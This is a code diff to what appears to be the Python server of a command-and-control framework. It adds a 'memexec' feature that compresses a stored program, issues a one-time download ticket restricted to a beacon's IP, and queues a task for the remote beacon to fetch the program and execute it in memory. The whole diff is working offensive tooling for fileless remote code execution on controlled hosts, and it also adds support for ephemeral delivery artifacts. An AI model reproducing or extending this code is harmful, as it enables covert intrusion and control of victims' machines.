@@ -8,6 +8,7 @@ import re
 import secrets
 import threading
 import time
+import zlib
 from contextlib import contextmanager
 from pathlib import Path
 
@@ -506,7 +507,8 @@ class FileTransferStore:
     def create_artifact_from_temp(self, temp_path: Path, *, name: str, size: int, sha256: str,
                                   source: str, beacon_id: str = "", source_ip: str = "",
                                   original_path: str = "", platform: str = "",
-                                  folder: str | None = None, filename: str | None = None) -> dict:
+                                  folder: str | None = None, filename: str | None = None,
+                                  ephemeral: bool = False) -> dict:
         artifact_id = new_id("file_")
         storage_folder = folder or self.random_folder()
         storage_filename = filename or self.storage_name(name)
@@ -539,6 +541,7 @@ class FileTransferStore:
             "platform": platform,
             "created_at": now_iso(),
             "status": "ready",
+            "ephemeral": bool(ephemeral),
         }
         self._write_json(self.artifacts_dir / f"{artifact_id}.json", record)
         return record
@@ -727,3 +730,86 @@ class FileManager:
             display=f"下发文件 {target_path}",
         )
         return {"task": task, "ticket": ticket, "beacon_id": beacon_id, "artifact_id": artifact_id, "path": target_path}
+    def memexec(self, args: dict) -> dict:
+        beacon_id = str(args.get("beacon_id", ""))
+        beacon = self.runtime._require_online_beacon(beacon_id)
+        artifact_id = str(args.get("artifact_id", ""))
+        artifact = self.store.artifact_record(artifact_id)
+        if not artifact:
+            raise ValueError("artifact not found")
+        source_path = self.store.artifact_path(artifact_id)
+        if not source_path.is_file():
+            raise ValueError("artifact file not found")
+        raw_compress = args.get("compress", True)
+        if isinstance(raw_compress, bool):
+            compress = raw_compress
+        else:
+            compress = str(raw_compress).strip().lower() not in {"0", "false", "no", "off", ""}
+        delivery_artifact = artifact
+        compression = ""
+        if compress:
+            raw = source_path.read_bytes()
+            packed = zlib.compress(raw, 6)
+            if len(packed) < len(raw):
+                temp = self.store.new_temp_path("memexec")
+                temp.write_bytes(packed)
+                delivery_artifact = self.store.create_artifact_from_temp(
+                    temp,
+                    name=f"{artifact.get('name', 'program')}.z",
+                    size=len(packed),
+                    sha256=hashlib.sha256(packed).hexdigest(),
+                    source="memexec",
+                    beacon_id=beacon_id,
+                    original_path=str(artifact.get("name") or ""),
+                    platform=str(beacon.get("platform") or ""),
+                    ephemeral=True,
+                )
+                compression = "zlib"
+        try:
+            timeout = max(0.5, min(float(args.get("timeout", 60)), 3600.0))
+        except (TypeError, ValueError) as exc:
+            raise ValueError("timeout must be a number") from exc
+        delivery_size = int(delivery_artifact.get("size", 0) or 0)
+        original_size = int(artifact.get("size", 0) or 0)
+        ticket = self.store.create_ticket(
+            direction="download",
+            beacon_id=beacon_id,
+            source_ip=str(beacon.get("remote_ip") or ""),
+            max_bytes=max(delivery_size, 1),
+            allowed_ips=args.get("allowed_ips") or self._allowed_ips(str(beacon.get("remote_ip") or "")),
+            ttl_seconds=int(args.get("ttl_seconds", 300) or 300),
+            max_uses=1,
+        )
+        ticket = self._with_url(ticket)
+        concrete_path = f"/d/{ticket['token']}/{quote(str(delivery_artifact.get('storage_folder') or ''), safe='')}/{quote(str(delivery_artifact.get('storage_filename') or ''), safe='')}"
+        concrete_url = self._public_url(concrete_path)
+        ticket["download_url"] = concrete_url
+        task = self.runtime.tasks.create_task(
+            beacon_id,
+            plugin="memexec",
+            args={
+                "url": concrete_url,
+                "mode": "url",
+                "compression": compression,
+                "max_bytes": max(original_size, delivery_size, 1),
+                "timeout": timeout,
+                "ticket_id": ticket["ticket_id"],
+                "source_artifact_id": artifact_id,
+                "delivery_artifact_id": delivery_artifact.get("artifact_id"),
+                "compressed": bool(compression),
+            },
+            risk="R3",
+            display=f"内存执行 {artifact.get('name', 'program')}",
+        )
+        return {
+            "task": task,
+            "ticket": ticket,
+            "beacon_id": beacon_id,
+            "artifact_id": artifact_id,
+            "delivery_artifact_id": delivery_artifact.get("artifact_id"),
+            "compressed": bool(compression),
+            "compression": compression,
+            "download_url": concrete_url,
+            "mode": "server",
+        }
+
